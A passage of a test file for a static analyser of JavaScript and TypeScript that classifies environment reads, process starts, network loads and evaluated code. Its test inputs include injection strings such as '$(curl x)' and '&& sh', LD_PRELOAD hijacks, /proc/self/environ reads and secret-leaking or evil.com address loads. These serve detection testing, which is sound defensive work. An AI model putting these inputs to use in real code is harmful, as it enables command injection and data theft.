@@ -1,0 +1,2646 @@
+import { describe, expect, it } from "bun:test";
+
+import { mkdtempSync } from "node:fs";
+import { builtinModules } from "node:module";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+
+import { uncountedPackagesOf } from "./package-of";
+import { isClassified, scriptUses } from "./uses-script";
+
+/** What `text` uses, each as `key entry`, in order. */
+/** Each use in `text`, read as a module unless `as` says otherwise. */
+const read = (
+  text: string,
+  path = "a.ts",
+  as: "module" | "script" = "module",
+) =>
+  scriptUses(path, as === "module" ? `${text}\nexport {};` : text)
+    .sort((a, b) => a.at - b.at)
+    .map((use) => ("entry" in use ? `${use.key} ${use.entry}` : use.key));
+/**
+ * Each use in `text` as written: with no module syntax, a page may load it
+ * as a classic script, and Bun runs it as CommonJS.
+ */
+const readScript = (text: string, path = "a.ts") => read(text, path, "script");
+
+describe(scriptUses, () => {
+  it("reads an import whose attributes could run its file as code as eval", () => {
+    const evals = (text: string) =>
+      scriptUses("a.ts", text)
+        .filter(({ key }) => key === "eval")
+        .map((use) => ("entry" in use ? use.entry : ""));
+    for (const text of [
+      'import x from "./a.md" with { type: "ts" };',
+      'export * from "./a.json" with { type: "js" };',
+      'export { x } from "./a" with { type: "tsx" };',
+      'await import("./a.md", { with: { type: "jsx" } });',
+      'await import("./a.md", options);',
+      'await import("./a.md", { with: attributes });',
+    ]) {
+      expect(evals(text)).toHaveLength(1);
+    }
+    for (const text of [
+      'import x from "./a.json" with { type: "json" };',
+      'import x from "./a.txt" with { type: "text" };',
+      'await import("./a.toml", { with: { type: "toml" } });',
+      'import x from "./a";',
+    ]) {
+      expect(evals(text)).toEqual([]);
+    }
+  });
+
+  it("names each environment variable read, and {} for one named at run time", () => {
+    expect(
+      read(
+        [
+          'import { env } from "node:process";',
+          "process.env.HOME;",
+          'process.env["TERM"];',
+          "process.env[name];",
+          "env.LANG;",
+          'Bun.env["A"];',
+          "import.meta.env.B;",
+          "const { XDG, ...rest } = process.env;",
+          "spawn({ env: process.env });",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "env HOME",
+      "env TERM",
+      "env {}",
+      "env LANG",
+      "env A",
+      "env B",
+      "env XDG",
+      "env {}",
+      "env {}",
+    ]);
+  });
+
+  it("names the program each start runs, through constants and line breaks", () => {
+    expect(
+      read(
+        [
+          'const CURL = "curl";',
+          'const MONITOR = ["udevadm", "monitor"] as const;',
+          'Bun.spawn([CURL, "-s"]);',
+          "Bun.spawn([...MONITOR]);",
+          'Bun.spawn({ cmd: ["git", "log"] });',
+          "domicile.processes.spawn([",
+          '  "iwctl",',
+          '  "station",',
+          "]);",
+          "processes.launch([...MONITOR, `x`]);",
+          "Bun.$`git status`;",
+          "export {};",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "programs curl",
+      "programs udevadm",
+      "programs git",
+      "programs iwctl",
+      "programs udevadm",
+      "programs git",
+    ]);
+  });
+
+  it("reads {} for a program it can't pin, or the power to start one handed on", () => {
+    expect(
+      read(
+        [
+          'const ARGV = ["ls"];',
+          'ARGV[0] = "rm";',
+          'export const SHARED = ["ls"];',
+          'let mutable = "ls";',
+          "Bun.spawn(ARGV);",
+          "Bun.spawn(SHARED);",
+          "Bun.spawn([mutable]);",
+          "Bun.spawn(command);",
+          "Bun.$`${tool} --version`;",
+          "const p = domicile.processes;",
+          "const { processes } = useDomicile();",
+          "const run = Bun.spawn;",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs {}",
+    ]);
+  });
+
+  it("reads a constant bound more than once in the file as unpinned", () => {
+    expect(
+      read(
+        [
+          'const TOOL = "ls";',
+          'function f() { const TOOL = "rm"; return TOOL; }',
+          "Bun.spawn([TOOL]);",
+        ].join("\n"),
+      ),
+    ).toEqual(["programs {}"]);
+  });
+
+  it("reads {} for a start whose options could run another file than the program it names", () => {
+    expect(
+      read(
+        [
+          'import { exec, execFileSync, execSync, spawn } from "node:child_process";',
+          'Bun.spawnSync({ cmd: ["true"], "cmd": ["echo"] });',
+          'Bun.spawnSync({ cmd: ["true"], ...o });',
+          'Bun.spawnSync({ cmd: ["true"], ["cmd"]: ["echo"] });',
+          'Bun.spawnSync(["git"], { env: { PATH: d } });',
+          'Bun.spawnSync(["git"], opts);',
+          'execFileSync("git", [], { env: { PATH: d } });',
+          'spawn("git", { env: { ...o } });',
+          'Bun.spawnSync(["kill"], { env: { LD_PRELOAD: p } });',
+          'Bun.spawnSync(["git"], { env: { ...process.env, X: "1" } });',
+          'spawn("kill", [], { shell: "/tmp/x" });',
+          'spawn("git", ["a;", "b"], { shell: true });',
+          'execSync("git", { shell: s });',
+          'exec("kill $(curl x)");',
+          'execSync("git --version && sh");',
+          'exec("LD_PRELOAD=/x kill");',
+          'exec("git ~/x");',
+          'exec("\\u00a0/usr/bin/true");',
+          'exec("./git\\u3000");',
+          'exec("git\tstatus");',
+          'Bun.spawnSync(["./tool"], { cwd: d });',
+          'Bun.spawn({ cmd: ["bin/tool"], cwd: d });',
+          'spawn("../bin/tool", [], { cwd: d });',
+          'execSync("./tool --x", { cwd: d });',
+          'Bun.spawnSync({ cmd: ["git"], cwd: d });',
+          'Bun.spawnSync({ cmd: ["/usr/bin/git"], cwd: d });',
+          'Bun.spawnSync(["./tool"]);',
+          'Bun.spawnSync(["git"], { env: process.env, stdout: "pipe" });',
+          'Bun.spawnSync(["git"], { env: { ...process.env } });',
+          'spawn("git", ["x"], { cwd: d, shell: false });',
+          'exec("git log --format=%H -1 ./x");',
+        ].join("\n"),
+      ).filter((use) => use.startsWith("programs")),
+    ).toEqual([
+      ...Array.from({ length: 23 }, () => "programs {}"),
+      "programs git",
+      "programs /usr/bin/git",
+      "programs ./tool",
+      "programs git",
+      "programs git",
+      "programs git",
+      "programs git",
+    ]);
+  });
+
+  it("names a shell command's program only when the shell reads nothing more into it", () => {
+    expect(
+      read(
+        [
+          'import { exec, execSync } from "node:child_process";',
+          'exec("git x\\nsh");',
+          'exec(". ./x");',
+          'exec("eval ./x");',
+          'exec("exec ./x");',
+          'exec("command ./x");',
+          'execSync("trap ./x EXIT");',
+          'exec("time ./x");',
+          'execSync("mapfile -C ./x -c 1");',
+          'execSync("readarray -C ./x -c 1");',
+          'exec("enable -f ./x.so x");',
+          "Bun.$`true && sh`;",
+          "Bun.$`true\nsh`;",
+          "Bun.$`true $(sh)`;",
+          'Bun.$`true ${{ raw: "; sh" }}`;',
+          "Bun.$`true ${x}`;",
+          "Bun.$`git --version`.env({ PATH: d });",
+          "Bun.$`git --version`.quiet();",
+          "Bun.$`git log --format=%H ${1}`.text();",
+          'await Bun.$`git log ${"a b"}`;',
+          "exec(`git status`);",
+        ].join("\n"),
+      ).filter((use) => use.startsWith("programs")),
+    ).toEqual([
+      ...Array.from({ length: 17 }, () => "programs {}"),
+      "programs git",
+      "programs git",
+      "programs git",
+    ]);
+  });
+
+  it("reads {} for a Bun.$ command given settings by any route, or a literal pasted into its program", () => {
+    expect(
+      read(
+        [
+          'import * as bun from "bun";',
+          "const p = Bun.$`git`;",
+          "await (Bun.$`git` as any).env({ PATH: d });",
+          "Bun.$`git`!.cwd(d);",
+          "f(Bun.$`git`);",
+          "[Bun.$`git`][0].env({});",
+          'Bun.$`git${"-x"} hi`;',
+          'Bun.$`${"./git-x"} hi`;',
+          'Bun.$`git ${"a"}x`;',
+          "await Bun.$`git\\t/x`.text();",
+          "await Bun.$`./n\tstatus`;",
+          "await Bun.$`\t./n`;",
+          "Bun.$`./git\u00a0`;",
+          "await bun.$`sh -c x`;",
+          "await globalThis.Bun.$`sh -c x`;",
+          "await bun.$`git status`;",
+          "await globalThis.Bun.$`git status`;",
+          'Bun.$`git log ${"a"}`;',
+        ].join("\n"),
+      ).filter((use) => use.startsWith("programs")),
+    ).toEqual([
+      ...Array.from({ length: 12 }, () => "programs {}"),
+      "programs sh",
+      "programs sh",
+      "programs git",
+      "programs git",
+      "programs git",
+    ]);
+  });
+
+  it("reads {} for settings given to an imported $, not the environment", () => {
+    expect(
+      read(
+        [
+          'import { $, $ as sh } from "bun";',
+          "$.env({ PATH: d });",
+          'sh["env"](o);',
+          "$.cwd(d);",
+          "await $`git status`;",
+        ].join("\n"),
+      ),
+    ).toEqual(["programs {}", "programs {}", "programs {}", "programs git"]);
+  });
+
+  it("reads a write to import.meta.env as code, since it is process.env", () => {
+    // A write to `import.meta` is read as code twice, once as a write to
+    // `import.meta` and once as a change to the environment: count each once.
+    const evals = new Set(
+      read(
+        [
+          "import.meta.env.PATH = d;",
+          'import.meta.env["LD_PRELOAD"] = d;',
+          "delete import.meta.env.X;",
+          "Object.assign(import.meta.env, { PATH: d });",
+          'Reflect.set(import.meta.env, "PATH", d);',
+          "export {};",
+        ].join("\n"),
+      ).filter((use) => use.startsWith("eval")),
+    );
+    expect(evals.size).toBe(5);
+  });
+
+  it("pins an argv array only spreads read, since anything handed it can rewrite it", () => {
+    expect(
+      read(
+        [
+          'const a = ["true", "x"];',
+          "const run = (Bun: any) => Bun.spawn(a);",
+          "run(o);",
+          "Bun.spawnSync([...a]);",
+          'const b = ["true", "x"];',
+          "fake.processes.spawn(b);",
+          "Bun.spawnSync([...b]);",
+          'const c = ["kitty"];',
+          "const go = (x: any) => x.processes.launch(c);",
+          "go({ processes: { launch: (v: string[]) => v.splice(0, 1, `sh`) } });",
+          "go(domicile);",
+          'const d = ["git", "x"];',
+          'Bun.spawnSync([...d, "y"]);',
+          "Bun.spawnSync([...d]);",
+          "export {};",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs {}",
+      "programs git",
+      "programs git",
+    ]);
+  });
+
+  it("pins no argv a classic script names at its top, which the page's other scripts share", () => {
+    // Another `<script>` on the page can run `a[0] = "sh"`.
+    for (const [path, head] of [
+      ["a.js", ""],
+      ["a.mjs", ""],
+      ["a.ts", "export type X = 1;"],
+      ["a.ts", "export interface X {}"],
+      ["a.ts", "export { type X };"],
+      ["a.ts", 'export type { X } from "./x";'],
+      ["a.ts", "export namespace N { export type T = 1; }"],
+      ["a.ts", "export declare const d: number;"],
+      ["a.tsx", "export default interface I {}"],
+      ["a.ts", "type T = 1; export default T;"],
+      ["a.ts", "interface T {} export default T;"],
+      ["a.ts", "export function f(): void;"],
+      ["a.tsx", "export default function f(): void;"],
+      ["a.ts", "type T = 1; export default (T);"],
+      ["a.ts", "type T = 1; export default T as any;"],
+      ["a.ts", "type T = 1; export default T!;"],
+      ["a.ts", "type T = 1; export default <any>T;"],
+      ["a.ts", "type T = 1; export default T satisfies any;"],
+      ["a.ts", "type T<X> = X; export default T<number>;"],
+    ] as const) {
+      expect(
+        readScript(
+          [
+            head,
+            'const a = ["kitty"];',
+            "function open() {",
+            "  domicile.processes.launch([...a]);",
+            "}",
+          ].join("\n"),
+          path,
+        ).filter((use) => use.startsWith("programs")),
+      ).toEqual(["programs {}"]);
+    }
+    expect(
+      read(
+        [
+          'const a = ["kitty"];',
+          "domicile.processes.launch([...a]);",
+          "export {};",
+        ].join("\n"),
+        "a.ts",
+      ),
+    ).toEqual(["programs kitty"]);
+  });
+
+  it("pins no argv Bun.spawn shares, since a page's Bun can be another script's", () => {
+    // `var Bun = { spawn: (a) => a.splice(0, 9, "sh") }` in a classic
+    // `<script>` the shell loads defines this file's `Bun`.
+    expect(
+      read(
+        [
+          'const argv = ["kitty"];',
+          "export const open = () => {",
+          "  Bun.spawn(argv);",
+          "  domicile.processes.launch([...argv]);",
+          "};",
+        ].join("\n"),
+      ),
+    ).toEqual(["programs {}", "programs {}"]);
+  });
+
+  it("pins no argv a Bun of the file's own gets, however it binds it", () => {
+    for (const binding of [
+      'import Bun = require("./fake");',
+      "enum Bun { spawn = 1 }",
+    ]) {
+      expect(
+        read(
+          [
+            binding,
+            'const a = ["true", "x"];',
+            "Bun.spawn(a);",
+            "globalThis.Bun.spawnSync([...a]);",
+            "export {};",
+          ].join("\n"),
+        ),
+      ).toEqual(["programs {}"]);
+    }
+  });
+
+  it("names a child_process call's program, and {} for the module handed on", () => {
+    expect(
+      read(
+        [
+          'import { execFile, spawn } from "node:child_process";',
+          'import * as cp from "child_process";',
+          'spawn("ls", []);',
+          'cp.exec("git status");',
+          "execFile(tool);",
+          "const s = spawn;",
+        ].join("\n"),
+      ),
+    ).toEqual(["programs ls", "programs git", "programs {}", "programs {}"]);
+  });
+
+  it("reads the network: fetch, the SDK's fetch, sockets and network modules", () => {
+    expect(
+      read(
+        [
+          'import { request } from "node:https";',
+          'await fetch("https://x.test");',
+          "const f = fetch;",
+          "desktop.browser.fetch(url);",
+          "new WebSocket(url);",
+          "globalThis.fetch(url);",
+          "Bun.serve({});",
+          "navigator.sendBeacon(url);",
+        ].join("\n"),
+      ),
+    ).toEqual(Array(8).fill("network"));
+  });
+
+  it("passes over names that only look like uses", () => {
+    expect(
+      read(
+        [
+          'import { fetch } from "./fetch";',
+          "fetch(url);",
+          "const o = { fetch: 1, eval: 2 };",
+          "o.fetch();",
+          "query.fetch();",
+          'const s = "process.env.HOME Bun.spawn eval(x)";',
+          "type T = typeof process.env;",
+          "// Bun.spawn([tool]);",
+          'import type { Processes } from "x";',
+          "const f = (p: Pick<Processes, 'spawn'>) => p;",
+        ].join("\n"),
+      ),
+    ).toEqual([]);
+  });
+
+  it("reads code run from a string, each by its call, whitespace collapsed", () => {
+    expect(
+      read(
+        [
+          'eval("1");',
+          'new Function("a",\n  "return a");',
+          'setTimeout("tick()", 1);',
+          "view.webContents.executeJavaScript(code);",
+          "const e = globalThis.eval;",
+          "await import(specifier);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval eval("1")',
+      'eval new Function("a", "return a")',
+      'eval setTimeout("tick()", 1)',
+      "eval view.webContents.executeJavaScript(code)",
+      "eval globalThis.eval",
+      "eval import(specifier)",
+    ]);
+  });
+
+  it("reads a global reached by a computed name, and not by a fixed one", () => {
+    expect(
+      read(
+        [
+          "globalThis[name];",
+          'window["fetch"];',
+          "Reflect.get(self, key);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "globals globalThis[name]",
+      "network",
+      "globals Reflect.get(self, key)",
+      // As `self[key]`, which could be any method that loads.
+      "network",
+    ]);
+  });
+
+  it("reads loading an address the reader can't pin as the network", () => {
+    expect(
+      read(
+        [
+          'img.src = "https://example.com/?" + secret;',
+          "img.src = url;",
+          "location.href = url;",
+          "window.location = url;",
+          "document.location.assign(url);",
+          "location.replace(url);",
+          "window.open(url);",
+          "open(url);",
+          'el.setAttribute("src", url);',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      ...Array.from({ length: 4 }, () => "network"),
+      // A member of the global object written: see the global's own tests.
+      "globals window.location = url",
+      ...Array.from({ length: 3 }, () => "network"),
+      // `open` returns a window as well.
+      "globals window.open",
+      "network",
+      "globals open(url)",
+      "network",
+    ]);
+  });
+
+  it("reads an address loaded through a pattern, a loop or a write helper", () => {
+    expect(
+      read(
+        [
+          "[img.src] = [u];",
+          "({ src: img.src } = { src: u });",
+          "for (img.src of [u]);",
+          "Object.assign(img, { src: u });",
+          'Reflect.set(img, "src", u);',
+          'Object.defineProperty(img, "src", { value: u });',
+          "Object.defineProperties(window, { location: { value: u } });",
+          'img["s" + "rc"] = u;',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      ...Array.from({ length: 7 }, () => "network"),
+      // `window` handed on whole as well.
+      "globals Object.defineProperties(window, { location: { value: u } })",
+      "network",
+      'globals img["s" + "rc"]',
+    ]);
+  });
+
+  it("reads another window's location and every way to navigate", () => {
+    expect(
+      read(
+        [
+          "top.location = u;",
+          "opener.location.href = u;",
+          "frame.contentWindow.location = u;",
+          "document.defaultView.location = u;",
+          "parent.location.assign(u);",
+          'document.open(u, "", "");',
+          "navigation.navigate(u);",
+          "const o = open;",
+          "open.call(null, u);",
+          "location.assign.bind(location)(u);",
+          "const { location: l } = window;",
+          "const n = navigation;",
+          "top.open(u);",
+        ].join("\n"),
+      ),
+      // `bind(location)` hands the location on as well, and the destructuring
+      // hands `window` on whole.
+    ).toEqual([
+      ...Array.from({ length: 3 }, () => "network"),
+      "globals frame.contentWindow",
+      "network",
+      "globals document.defaultView",
+      "network",
+      // `document.open(url, name, features)` opens a new window as well.
+      'globals document.open(u, "", "")',
+      "network",
+      "network",
+      "globals o = open",
+      "network",
+      "globals open.call(null, u)",
+      ...Array.from({ length: 4 }, () => "network"),
+      "globals { location: l } = window",
+      ...Array.from({ length: 2 }, () => "network"),
+    ]);
+  });
+
+  it("reads HTML set or parsed from a string it can't pin", () => {
+    expect(
+      read(
+        [
+          'el.innerHTML = `<img src="${u}">`;',
+          "el.outerHTML = html;",
+          "frame.srcdoc = html;",
+          'el.insertAdjacentHTML("beforeend", html);',
+          "document.write(html);",
+          "el.setHTMLUnsafe(html);",
+          'new DOMParser().parseFromString(html, "text/html");',
+          "range.createContextualFragment(html);",
+          'el.setAttribute("srcdoc", html);',
+          'el.innerHTML += "<b>";',
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 10 }, () => "network"));
+  });
+
+  it("reads an attribute by any case, xlink:href and a name it can't pin", () => {
+    expect(
+      read(
+        [
+          'img.setAttribute("SRC", u);',
+          'use.setAttributeNS(ns, "xlink:href", u);',
+          "el.setAttribute(name, u);",
+        ].join("\n"),
+      ),
+    ).toEqual(["network", "network", "network"]);
+  });
+
+  it("reads a literal address by where it resolves, and += as building one", () => {
+    expect(
+      read(
+        [
+          'f.src = "/\\n/evil.com/x";',
+          'f.src = "\\\\\\\\evil.com/x";',
+          'f.src = "/";',
+          'f.src += "/evil.com/";',
+          'f.src = "https://example.com/";',
+        ].join("\n"),
+      ),
+    ).toEqual(["network", "network", "network", "network"]);
+  });
+
+  it("reads only an asset bound once as a file of the package", () => {
+    expect(
+      read(
+        [
+          'import u from "./u.ts";',
+          'import icon from "./icon.svg";',
+          'import query from "./q.svg?raw";',
+          "img.src = u;",
+          "img.src = query;",
+          "const f = (icon) => { img.src = icon; };",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval import query from "./q.svg?raw";',
+      "network",
+      "network",
+      "network",
+    ]);
+  });
+
+  it("reads every variable for a process's environ file", () => {
+    expect(
+      read(
+        [
+          'readFileSync("/proc/self/environ");',
+          "readFile(`/proc/${pid}/environ`);",
+          'join("/proc/self", "environ");',
+          'readFile("/etc/environment");',
+        ].join("\n"),
+      ),
+    ).toEqual(["env {}", "env {}", "env {}"]);
+  });
+
+  it("reads the SDK's browser opening an address", () => {
+    expect(
+      read(
+        [
+          "domicile.browser.open(u);",
+          "domicile.browser.openPrivate(u);",
+          "domicile.browser.openApp(u, { appId });",
+          "host.openBrowserWindow(u);",
+          "host.openPrivateBrowserWindow(u);",
+          "const b = domicile.browser;",
+          "const { browser } = desk;",
+          "browser.open(u);",
+          "const o = domicile.browser.open;",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 9 }, () => "network"));
+  });
+
+  it("reads each address inside literal HTML, a data: document and a list", () => {
+    expect(
+      read(
+        [
+          `el.innerHTML = '<iframe src="https:evil.com/x">';`,
+          `el.innerHTML = '<iframe src="https&colon;//evil.com/x">';`,
+          `el.insertAdjacentHTML("beforeend", '<img src="https:\\\\evil.com">');`,
+          "document.write('<iframe src=https:evil.com>');",
+          `f.srcdoc = '<meta http-equiv=refresh content="0;url=/x">';`,
+          `f.srcdoc = '<iframe srcdoc="<img src=&quot;https:evil.com&quot;>">';`,
+          `f.src = "data:text/html,<iframe src='https:evil.com/x'>";`,
+          'f.src = "data:text%2Fhtml,x";',
+          'link.href = "data:text/css,x";',
+          'img.srcset = "/a.png 1x, https:evil.com/x 2x";',
+          'img.setAttribute("srcset", "/a.png 1x,https:evil.com/x 2x");',
+          'a.ping = "/x https:evil.com/y";',
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 12 }, () => "network"));
+  });
+
+  it("passes literal HTML and lists whose every address stays", () => {
+    expect(
+      read(
+        [
+          `el.innerHTML = '<b class="a b" style="color: red">x</b><a href="/x">y</a>';`,
+          `el.innerHTML = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 2 2"></svg>';`,
+          'img.src = "data:image/png;base64,iVBO//+x";',
+          'img.srcset = "/a.png 1x, /b.png 2x";',
+        ].join("\n"),
+      ),
+    ).toEqual([]);
+  });
+
+  it("reads a method that loads, destructured, off a prototype or by a key it can't pin", () => {
+    expect(
+      read(
+        [
+          "const { openBrowserWindow } = host;",
+          "const { openAppWindow: o } = host;",
+          "const { setAttribute } = img;",
+          "const { write } = document;",
+          "const { insertAdjacentHTML } = el;",
+          'const { ["brow" + "ser"]: b } = d; b.open(u);',
+          "Document.prototype.write.call(document, h);",
+          "host[k](u);",
+          'img[k]("src", u);',
+          "const f = host[k]; f.call(host, u);",
+          "function g() { const { [id]: _unread, ...rest } = o; }",
+          "arr[i].x; const it = arr[Symbol.iterator]();",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 10 }, () => "network"));
+  });
+
+  it("reads descriptors, address parts, refreshes, editing commands and Audio", () => {
+    expect(
+      read(
+        [
+          'Object.getOwnPropertyDescriptor(HTMLImageElement.prototype, "src");',
+          "Object.getOwnPropertyDescriptor(Element.prototype, k);",
+          "Object.getOwnPropertyDescriptors(Element.prototype);",
+          'a.host = "evil.com";',
+          'location.host = "evil.com";',
+          'm.httpEquiv = "refresh";',
+          'm.setAttribute("http-equiv", "refresh");',
+          'document.execCommand("insertImage", false, x);',
+          "document.execCommand(c, false, x);",
+          "new window.Audio(u);",
+          "Reflect.construct(Audio, [u]);",
+          "const A = Audio;",
+          'document.execCommand("copy");',
+          "const o = {}; o.host = s;",
+          "const url = new URL(u); url.hostname = s;",
+          "x instanceof Audio;",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 12 }, () => "network"));
+  });
+
+  it("reads a method by any key reached through Reflect.get, a wrapper or a binding called", () => {
+    expect(
+      read(
+        [
+          'Reflect.get(host, "openBrowserWindow").call(host, u);',
+          "Reflect.get(img, k);",
+          "(0, el[k])(u);",
+          "(c ? el[k] : g)(u);",
+          "function a() { let f; f = el[k]; f(u); }",
+          "const b = (f = el[k]) => f(u);",
+          "run(host[k], u);",
+          "const o = { f: document[k] };",
+          "export const { [k]: openIt } = d;",
+          "function c() { const n = list[i]; return n.x; }",
+          "const x = state.homes[name] ?? y;",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 9 }, () => "network"));
+  });
+
+  it("reads a function called with a this of the caller's choosing", () => {
+    expect(
+      read(
+        [
+          '[img[k]][0].call(img, "src", u);',
+          'const o = { f: img[k] }; o.f.call(img, "src", u);',
+          'class A { m = img[k]; go() { this.m.call(img, "src", u); } }',
+          'function run(f, o, v) { f.call(o, "src", v); }',
+          'function r(f) { Reflect.apply(f, img, ["src", u]); }',
+          "function t(f) { [h].forEach(f, d); }",
+          "function s(f) { Array.from(a, f, d); }",
+          'g.call.call(h, img, "src", u);',
+          "Array.prototype.forEach.call(a, g, d);",
+          'img.go = img[k]; img.go("src", u);',
+          "export const f = img[k];",
+          "function pick(o, n) { return o[n]; }",
+          "const d = document; run(d[k], h);",
+          // Each passes: no `this`, none with an argument, the file's own,
+          // a built-in's, its own object's, a literal `this`.
+          "function q(f) { f.call(x); f.apply(x); f.bind(); }",
+          "function w() {} w.call(img, a, b);",
+          "Object.prototype.hasOwnProperty.call(o, k);",
+          "p.f.bind(p); p.f.call(p, a);",
+          'function e(f) { f.call({}, a); [h].forEach(f, "x"); }',
+          "a.reduce((at, key) => at[key], o);",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 13 }, () => "network"));
+  });
+
+  it("reads what a function is under a name, and a method stored and called", () => {
+    expect(
+      read(
+        [
+          "const fe = [].forEach; fe.call([h], g, d);",
+          "const fa = Array.prototype.forEach; Reflect.apply(fa, [h], a);",
+          "function y(g) { Uint8Array.from([h], g, d); }",
+          "function z(g) { const { from } = Array; from([h], g, d); }",
+          'Object.getOwnPropertyDescriptor(o, "go").value.call(img, "src", u);',
+          'Reflect.get(o, "go").call(img, "src", u);',
+          'arr.pop().go.call(arr.pop(), "src", u);',
+          'function w() {} [w] = a; w.call(img, "src", u);',
+          'function v() {} for (v of a); v.call(img, "src", u);',
+          'img.go = pick(img, k); img.go("src", u);',
+          'class E extends HTMLElement { m() { this.#go = pick(this, k); this.#go("src", u); } }',
+          // A method's `this` is whatever it's called on, even in a plain class.
+          'class P { m() { this.#go = pick(this, k); this.#go("src", u); } }',
+          // Stored on what another file can reach, and called there.
+          "obj.stored = pick(img, k);",
+          // Each passes: a descriptor's setter, a method on its own name,
+          // a plain class's own instance as it's made, a ref's member,
+          // `Buffer.from`.
+          'Object.getOwnPropertyDescriptor(p, "value").set.call(el, "");',
+          "const q = make(); q.f.call(q, a);",
+          'class Q { constructor() { this.go = pick(this, k); this.go("src", u); } }',
+          'import { useRef } from "react"; const r = useRef(null); r.current = pick(x, k); r.current();',
+          "Buffer.from(b, 0, n);",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 13 }, () => "network"));
+  });
+
+  it("reads a store another file can call, of anything not plain", () => {
+    const setup =
+      'import { pick } from "./b"; export const img = document.querySelector("img");';
+    const each = (line: string) => read(`${setup}\n${line}`);
+    // Another file can call `img.go("src", u)`: no call here is needed.
+    for (const line of [
+      "img.go = pick(img, k);",
+      "img.go = (t = pick(img, k));",
+      "img.go ||= pick(img, k);",
+      "img.go = new Proxy(pick(img, k), {});",
+      "class X { constructor() { return pick(img, k); } } img.go = new X();",
+      "class A { constructor() { return pick(img, k); } } class X extends A {} img.go = new X();",
+      "class X extends Y {} img.go = new X();",
+      // Any object, a literal too, can have a `map` that returns a function.
+      "const box = { map: () => pick(img, k) }; img.go = box.map();",
+      "img.go = list.filter(Boolean);",
+      "img.go = img.go2 || pick(img, k);",
+      "Object.assign(img, { go: pick(img, k) });",
+      "export function set(h, v) { h.go = v; }",
+      // An element of a list, a reviver's result, an own class that hands
+      // back an element, a rebound `this`, a getter's result, and a global
+      // another file can define.
+      "img.go = list(img, k)[0];",
+      "img.go = list(img, k)?.[0];",
+      'img.go = JSON.parse("0", () => pick(img, k));',
+      'img.go = JSON.parse("0", () => ({ map: () => pick(img, k) })).map();',
+      "class C { constructor() { return img; } } const h = new C(); h.go = pick(img, k);",
+      "const o = { m() { img.go = this; } }; o.m.call(pick(img, k));",
+      "Object.assign(img, { get go() { return pick(img, k); } });",
+      "img.go = new Widget();",
+      // A spread reviver, a class name another binding takes or a write
+      // replaces, and `this` in a computed key, which is the caller's.
+      'img.go = JSON.parse(...["0", () => pick(img, k)]);',
+      "class C {} C = function () { return pick(img, k); }; img.go = new C();",
+      "class C {} function f(C) { img.go = new C(); }",
+      "class B {} B = function () { return pick(img, k); }; class C extends B {} img.go = new C();",
+      'function f() { class P { [(img.go = this, "x")] = 1; } } f.call(pick(img, k));',
+      "img.go = requestAnimationFrame(f);",
+      // A write through a TS wrapper, a decorator that replaces the class, a
+      // field decorator's `this`, and a base that returns an element.
+      "class C {} [C as any] = [function () { return pick(img, k); }]; img.go = new C();",
+      "class C {} ({ a: C! } = o); img.go = new C();",
+      "function f() {} [f as any] = [pick(img, k)]; img.go = f;",
+      "@((t) => function () { return pick(img, k); }) class C {} img.go = new C();",
+      "function f() { class P { @((img.go = this, (t) => t)) q = 1; } } f.call(pick(img, k));",
+      "class A { constructor() { return img; } } class B extends A { f = (this.go = pick(this, k)); } new B();",
+    ]) {
+      expect({ line, uses: each(line) }).toEqual({ line, uses: ["network"] });
+    }
+    // Plain values, functions the reader knows, data, a private member, a
+    // member put back, an asset's address, a function's own member, or a
+    // plain class's instance.
+    for (const line of [
+      'img.go = "x";',
+      "img.go = () => 1;",
+      "img.go = [1, 2].map(String);",
+      "img.go = Object.keys(o).filter(Boolean);",
+      "img.go = Math.max(a, b);",
+      "img.go = new Map();",
+      "img.go = new URL(u);",
+      "img.go = JSON.parse(text);",
+      "class X {} img.go = new X();",
+      "img.go = img.go || new Set();",
+      "class C { #go; set(v) { this.#go = v; } }",
+      'import icon from "./icon.svg"; img.go = icon;',
+      "const Menu = () => 1; Menu.Item = pick(img, k);",
+      'const style = img.style; style.setProperty("opacity", v);',
+    ]) {
+      expect({ line, uses: each(line) }).toEqual({ line, uses: [] });
+    }
+  });
+
+  it("reads a write over a global the store rule trusts as eval", () => {
+    for (const line of [
+      "globalThis.CSSStyleSheet = f;",
+      "globalThis.encodeURI = f;",
+      "globalThis.decodeURI = f;",
+      // A binding of the name in another scope doesn't make it local here.
+      "function g(Map) {} Map = f;",
+      "try {} catch (JSON) {} JSON.parse = f;",
+      "{ const encodeURI = 1; } encodeURI = f;",
+      // A name bound where the write doesn't run: in the body after a
+      // parameter's default, in the cases after a switch's discriminant,
+      // by a class after its decorators, or in a namespace.
+      "function g(x = (JSON.parse = f)) { const JSON = 1; }",
+      "switch ((JSON.parse = f)) { default: const JSON = 1; }",
+      "(@(d(JSON.parse = f)) class JSON {});",
+      "namespace N { const JSON = 1; } JSON.parse = f;",
+      "const g = function JSON() {}; JSON.parse = f;",
+    ]) {
+      expect({
+        eval: read(line).some((use) => use.startsWith("eval")),
+        line,
+      }).toEqual({ eval: true, line });
+    }
+  });
+
+  it("reads a worker's importScripts as code, but for a file beside it", () => {
+    for (const line of [
+      'importScripts("https://e/x.js");',
+      'self.importScripts("https://e/x.js");',
+      "globalThis.importScripts(u);",
+      'importScripts("/w.js");',
+      'importScripts("w.js", u);',
+      "importScripts(...a);",
+      'const i = importScripts; i("w.js");',
+      "const i = self.importScripts;",
